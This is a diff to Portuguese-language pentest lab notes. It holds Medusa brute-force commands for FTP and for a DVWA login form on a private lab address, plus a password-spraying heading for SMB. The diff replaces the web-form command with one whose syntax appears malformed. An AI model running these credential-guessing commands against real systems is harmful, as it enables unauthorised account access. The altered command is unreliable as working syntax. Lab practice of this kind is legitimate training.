@@ -15,11 +15,10 @@ medusa -h 192.168.56.103 -U users.txt -P pass.txt -M ftp -t 6
 ## Cenário 2 — Formulário web (DVWA)
 
 ```bash
-medusa -h 192.168.56.103 -U users.txt -P pass.txt -M http \
-  -m DIR:/dvwa/vulnerabilities/brute/ \
-  -m FORM:"username=^USER^&password=^PASS^&Login=Login" \
-  -m DENY_SIGNAL:"Username and/or password incorrect" \
-  -T 4
+medusa -h 192.168.56.103 -U users.txt -P pass.txt -M http\
+-m PAGE: '/dvwa/login.php' \
+-m FORM: 'username=^USER^&password=^PASS^&Login=Login' \
+-m 'FAIL=Login failed' -t 6
 ```
 ## Cenário 3 — Password spraying em SMB
 
